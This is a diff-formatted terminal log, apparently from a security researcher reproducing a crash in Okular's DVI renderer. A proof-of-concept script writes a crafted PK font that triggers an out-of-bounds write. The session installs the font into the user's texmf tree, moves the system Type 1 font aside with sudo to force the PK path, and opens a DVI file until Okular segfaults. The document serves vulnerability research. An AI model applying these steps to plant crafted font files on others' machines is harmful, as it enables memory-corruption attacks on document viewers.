@@ -1,0 +1,102 @@
+nolan@nolan-MS-7C31:~/文件/CVE/Okular$ python3 poc.py
+Created malicious.pk (38 bytes)
+PK_repeat_count = 65534, buffer = 8 bytes -> OOB write
+nolan@nolan-MS-7C31:~/文件/CVE/Okular$ # 放到 texmf
+mkdir -p ~/texmf/fonts/pk/lexmarks/public/cm/dpi1200/
+cp malicious.pk ~/texmf/fonts/pk/lexmarks/public/cm/dpi1200/cmr10.1200pk
+
+# 移走 pfb 強迫走 PK 路徑
+sudo mv /usr/share/texlive/texmf-dist/fonts/type1/public/amsfonts/cm/cmr10.pfb /tmp/cmr10.pfb.bak
+
+# 你需要一個 DVI 檔案——用之前的 test.dvi 或現在造一個
+# 如果沒有 test.dvi：
+echo '\documentclass{article}\begin{document}A\end{document}' > test.tex
+pdflatex test.tex 2>/dev/null || latex test.tex
+
+# 跑 Okular
+okular test.dvi
+
+# 記得還原
+sudo mv /tmp/cmr10.pfb.bak /usr/share/texlive/texmf-dist/fonts/type1/public/amsfonts/cm/cmr10.pfb
+[sudo] nolan 的密碼：
+mv: 無法取得 '/usr/share/texlive/texmf-dist/fonts/type1/public/amsfonts/cm/cmr10.pfb' 的資訊: 沒有此一檔案或目錄
+This is pdfTeX, Version 3.141592653-2.6-1.40.26 (TeX Live 2025/dev/Debian) (preloaded format=pdflatex)
+ restricted \write18 enabled.
+entering extended mode
+(./test.tex
+LaTeX2e <2024-11-01> patch level 2
+L3 programming layer <2025-01-18>
+(/usr/share/texlive/texmf-dist/tex/latex/base/article.cls
+Document Class: article 2024/06/29 v1.4n Standard LaTeX document class
+(/usr/share/texlive/texmf-dist/tex/latex/base/size10.clo))
+(/usr/share/texlive/texmf-dist/tex/latex/l3backend/l3backend-pdftex.def)
+No file test.aux.
+
+[1{/var/lib/texmf/fonts/map/pdftex/updmap/pdftex.map}] (./test.aux) )
+!pdfTeX error: pdflatex (file cmr10.pfb): cannot open Type 1 font file for read
+ing
+ ==> Fatal error occurred, no output PDF file produced!
+This is pdfTeX, Version 3.141592653-2.6-1.40.26 (TeX Live 2025/dev/Debian) (preloaded format=latex)
+ restricted \write18 enabled.
+entering extended mode
+(./test.tex
+LaTeX2e <2024-11-01> patch level 2
+L3 programming layer <2025-01-18>
+(/usr/share/texlive/texmf-dist/tex/latex/base/article.cls
+Document Class: article 2024/06/29 v1.4n Standard LaTeX document class
+(/usr/share/texlive/texmf-dist/tex/latex/base/size10.clo))
+(/usr/share/texlive/texmf-dist/tex/latex/l3backend/l3backend-dvips.def)
+(./test.aux)
+[1] (./test.aux) )
+Output written on test.dvi (1 page, 248 bytes).
+Transcript written on test.log.
+kf.windowsystem: static int KX11Extras::currentDesktop() may only be used on X11
+org.kde.okular.generators.dvi.core: Fatal Error: "未預期的 255 在 PK 檔案 /home/nolan/texmf/fonts/pk/lexmarks/public/cm/dpi1200/cmr10.1200pk"
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a64afa0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a64afa0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject::installEventFilter(): Cannot filter events for objects in a different thread.
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject::installEventFilter(): Cannot filter events for objects in a different thread.
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::ScrollBarEngine(0x55682a636fc0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::ScrollBarEngine(0x55682a636fc0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::ScrollBarEngine(0x55682a636fc0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::ScrollBarEngine(0x55682a636fc0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a64adf0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a64adf0), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject::installEventFilter(): Cannot filter events for objects in a different thread.
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+QObject: Cannot create children for a parent that is in a different thread.
+(Parent is Breeze::WidgetStateEngine(0x55682a616f80), parent's thread is QThread(0x55682a39b8d0), current thread is Okular::PixmapGenerationThread(0x55682b41a1b0)
+KCrash: Application 'okular' crashing... crashRecursionCounter = 2
+程式記憶體區段錯誤 (核心已傾印)
+nolan@nolan-MS-7C31:~/文件/CVE/Okular$
